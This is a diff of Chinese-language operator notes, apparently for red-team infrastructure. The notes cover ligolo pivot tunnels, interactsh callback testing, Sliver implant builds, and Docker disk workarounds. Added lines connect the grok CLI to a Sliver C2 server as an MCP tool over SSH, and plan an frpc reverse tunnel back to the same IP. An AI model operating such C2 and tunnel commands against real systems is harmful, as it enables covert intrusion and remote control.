@@ -61,10 +61,15 @@ ligolo-agent -connect 45.32.52.156:11601 -ignore-cert
 - **OOB 已可用（公共 interactsh）**：服务器装了 `/opt/arsenal/bin/interactsh-client`，用 `-s oast.pro` 实测 DNS+HTTP 回调均能收到（日志记录到来源 IP）。自有域名 OOB 待 NS 委派：`actibot.net` NS 在 Cloudflare，`qy-quant.com` NS 在 julydns，均需面板权限添加 NS 记录后才能启动 `interactsh-server`。
 - **implant 生成注意事项**：编译期间内存会打到 ~900M + 用 swap，耗时 5 分钟左右；期间别做其它重活。`test-linux` 生成命令见上方 console 示例（替换文件名即可）。
 
-## 待办
+## 待办与替代方案（2026-12-26 更新）
 
-- **工具面镜像**：`docker/Dockerfile.arsenal` 已写好（基于 `hexstrike-kali:v6-full` 补 exploitation/password/forensics/pivot/OOB 工具），但在 Instabox 沙箱 `/data` 只剩 5.3G 时 `docker build` 报 `no space left on device` 失败（已清理 build cache）。需要扩容 `/data`（`instabox resize`）或删掉不用的旧镜像后重试构建。
+- **工具面镜像**：Instabox 当前是 free 套餐，`/data` 磁盘固定 20G（`instabox resize --disk` 对 free 计划无效），当前已用 17G/剩 2.7G，`docker build` 写层报 `no space left on device`。已改用无需重建镜像的方案：
+  - 把 `ligolo-proxy`、`ligolo-agent`、`interactsh-client` 装进宿主机持久目录 `/data/hexstrike-tools/bin`（容器内 `/opt/tools/bin`，并已在运行中的容器里软链到 `/usr/local/bin`）。
+  - `scripts/run-hexstrike.sh` 已加一行：容器启动后自动把 `/opt/tools/bin/*` 软链进 `/usr/local/bin`，重建容器也不丢。
+  - `docker/Dockerfile.arsenal` 保留，等磁盘 >= 30G 或升级套餐后再构建。
+- **grok MCP 已接 Sliver**：`grok mcp add sliver -- ssh -i C:\Users\88903\.ssh\id_ed25519 ... root@45.32.52.156 "/opt/arsenal/bin/sliver-client --config /opt/arsenal/sliver/mcp.cfg mcp"`，`grok mcp doctor` 显示 sliver 握手 OK、发现 11 个工具。
 - **自有域名 OOB**：在 Cloudflare / julydns 面板给 `oob.<domain>` 添加 NS 指向 45.32.52.156，再启动 `interactsh-server -d oob.<domain> -ip 45.32.52.156 -t <token>`。
+- **云电脑中转**：云电脑需用新 token 起 frpc 连回 45.32.52.156:7000（待你在云电脑上执行）。
 
 ## 已知限制
 
